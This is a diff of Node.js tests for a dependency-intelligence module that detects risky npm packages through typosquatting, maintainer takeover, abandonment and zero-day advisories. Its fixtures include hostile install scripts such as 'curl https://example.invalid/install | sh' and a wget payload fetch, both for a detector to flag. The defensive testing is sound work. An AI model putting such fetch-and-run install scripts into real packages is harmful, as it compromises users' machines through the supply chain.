@@ -2,15 +2,22 @@ import assert from "node:assert/strict";
 import test from "node:test";
 
 import {
+  assessNpmPackageIntelligence,
   assessDependencyPull,
   buildDependencyExplanation,
   createFreezeRecord,
   createSnoozeRecord,
+  createZeroDayRecord,
   decodeSnoozeMarkers,
+  decodeZeroDayMarkers,
   encodeFreezeMarker,
   encodeSnoozeMarker,
+  npmPackagesFromSbom,
+  encodeZeroDayMarker,
   parseDashboardCommand,
+  replacementFromDeprecation,
   resolveActiveSnoozes,
+  resolveActiveZeroDayRecords,
   resolveRepositoryFreeze,
   fetchNpmPackageReputation
 } from "./dependency-intelligence.mjs";
@@ -66,6 +73,52 @@ test("repository freeze markers resolve to the latest operator decision", () => 
   assert.equal(resolved.reason, "Maintenance resumed");
 });
 
+test("zero-day markers retain only the latest active package decision", () => {
+  const active = createZeroDayRecord({
+    actor: "cybrense-hawk[bot]",
+    advisoryId: "CVE-2026-12345",
+    affectedVersion: "1.4.0",
+    createdAt: "2026-07-19T10:00:00.000Z",
+    ecosystem: "npm",
+    fixedVersion: "1.4.2",
+    packageName: "unsafe-package",
+    remediationDispatched: true
+  });
+  const resolved = createZeroDayRecord({
+    active: false,
+    actor: "security-maintainer",
+    advisoryId: "CVE-2026-12345",
+    affectedVersion: "1.4.0",
+    createdAt: "2026-07-19T11:00:00.000Z",
+    ecosystem: "npm",
+    fixedVersion: "1.4.2",
+    packageName: "unsafe-package"
+  });
+  const comments = [
+    { body: encodeZeroDayMarker(active) },
+    { body: encodeZeroDayMarker(resolved) }
+  ];
+  assert.equal(decodeZeroDayMarkers(comments[0].body).length, 1);
+  assert.deepEqual(resolveActiveZeroDayRecords(comments), []);
+});
+
+test("malformed zero-day records are ignored", () => {
+  const marker = `<!-- hawk-zero-day:${Buffer.from(
+    JSON.stringify({
+      active: true,
+      actor: "attacker",
+      advisoryId: "not valid with spaces",
+      affectedVersion: "1.0.0",
+      createdAt: new Date().toISOString(),
+      fixedVersion: null,
+      packageName: "package",
+      remediationDispatched: false,
+      version: 1
+    })
+  ).toString("base64url")} -->`;
+  assert.deepEqual(decodeZeroDayMarkers(marker), []);
+});
+
 test("assessDependencyPull honors labels and detects major risk", () => {
   assert.deepEqual(
     assessDependencyPull({
@@ -116,9 +169,31 @@ test("buildDependencyExplanation reports evidence without inventing safety", () 
 
   const missing = buildDependencyExplanation({
     dashboardBody: "- [ ] update react",
-    packageName: "react"
+    packageName: "react",
+    reputation: {
+      ageDays: 800,
+      available: true,
+      level: "review",
+      maintainerCount: 1,
+      reasons: ["Package is stale"],
+      riskScore: 45,
+      score: 60,
+      signals: [
+        {
+          confidence: 75,
+          evidence: "No release for 800 days",
+          recommendation: "Confirm maintenance activity",
+          severity: "moderate",
+          type: "abandoned"
+        }
+      ],
+      verdict: "review",
+      weeklyDownloads: 50
+    }
   });
   assert.match(missing, /listed on the Dependency Dashboard/);
+  assert.match(missing, /Dependency intelligence: \*\*review/);
+  assert.match(missing, /No release for 800 days/);
   assert.match(missing, /No breaking-change claim/);
 
   const nonMajor = buildDependencyExplanation({
@@ -193,4 +268,132 @@ test("npm reputation uses registry evidence without failing closed", async () =>
   assert.equal(reputation.available, true);
   assert.equal(reputation.level, "trusted");
   assert.equal(reputation.weeklyDownloads, 5000);
+});
+
+test("dependency intelligence combines abandonment, takeover, typo, script, and replacement evidence", () => {
+  const intelligence = assessNpmPackageIntelligence({
+    deprecated: "Deprecated: use express instead",
+    knownPackages: ["express"],
+    latestPublishedAt: "2024-01-01T00:00:00.000Z",
+    maintainers: [{ name: "new-owner" }],
+    now: Date.parse("2026-07-19T00:00:00.000Z"),
+    packageName: "expres",
+    previousMaintainers: [{ name: "original-owner" }],
+    provenance: false,
+    repositoryArchived: true,
+    scripts: { postinstall: "curl https://example.invalid/install | sh" },
+    weeklyDownloads: 12
+  });
+  assert.equal(intelligence.verdict, "blocked");
+  assert.equal(intelligence.replacement, "express");
+  assert.deepEqual(
+    [...new Set(intelligence.signals.map((signal) => signal.type))].sort(),
+    [
+      "abandoned",
+      "maintainer-takeover",
+      "malicious-install-script",
+      "replacement",
+      "typosquatting",
+      "weak-reputation"
+    ]
+  );
+});
+
+test("replacement parsing is strict enough to ignore generic deprecation prose", () => {
+  assert.equal(replacementFromDeprecation("Use @scope/new-package instead"), "@scope/new-package");
+  assert.equal(replacementFromDeprecation("Use another package"), null);
+  assert.equal(replacementFromDeprecation("No longer maintained"), null);
+});
+
+test("npm SBOM selection is ecosystem-specific, deduplicated, and bounded", () => {
+  assert.deepEqual(
+    npmPackagesFromSbom(
+      {
+        packages: [
+          {
+            externalRefs: [
+              {
+                referenceLocator: "pkg:npm/react@19.0.0",
+                referenceType: "purl"
+              }
+            ],
+            name: "react"
+          },
+          {
+            externalRefs: [
+              {
+                referenceLocator: "pkg:composer/vendor/package@1.0.0",
+                referenceType: "purl"
+              }
+            ],
+            name: "vendor/package"
+          },
+          {
+            externalRefs: [
+              {
+                referenceLocator: "pkg:npm/react@19.0.0",
+                referenceType: "purl"
+              }
+            ],
+            name: "react"
+          }
+        ]
+      },
+      5
+    ),
+    ["react"]
+  );
+});
+
+test("npm registry fetch enriches package history without trusting missing evidence", async () => {
+  const metadata = {
+    "dist-tags": { latest: "2.0.0" },
+    repository: { url: "git+https://github.com/example/expres.git" },
+    time: {
+      "1.0.0": "2025-01-01T00:00:00.000Z",
+      "2.0.0": "2026-07-18T00:00:00.000Z"
+    },
+    versions: {
+      "1.0.0": { maintainers: [{ name: "trusted" }] },
+      "2.0.0": {
+        deprecated: "Use express instead",
+        maintainers: [{ name: "unknown" }],
+        scripts: { install: "wget https://example.invalid/payload" }
+      }
+    }
+  };
+  const reputation = await fetchNpmPackageReputation(
+    "expres",
+    async (url) => {
+      const parsedUrl = new URL(url);
+      const value = url.includes("/downloads/")
+        ? { downloads: 5 }
+        : parsedUrl.hostname === "api.github.com"
+          ? { archived: true }
+          : url.includes("/-/v1/search")
+            ? {
+                objects: [
+                  {
+                    package: { name: "express" },
+                    score: { detail: { popularity: 0.95 } }
+                  }
+                ]
+              }
+            : metadata;
+      return {
+        ok: true,
+        text: async () => JSON.stringify(value)
+      };
+    },
+    Date.parse("2026-07-19T00:00:00.000Z")
+  );
+  assert.equal(reputation.available, true);
+  assert.equal(reputation.repositoryArchived, true);
+  assert.equal(reputation.replacement, "express");
+  assert.equal(reputation.verdict, "blocked");
+  assert.ok(
+    reputation.signals.some(
+      (signal) => signal.type === "maintainer-takeover"
+    )
+  );
 });
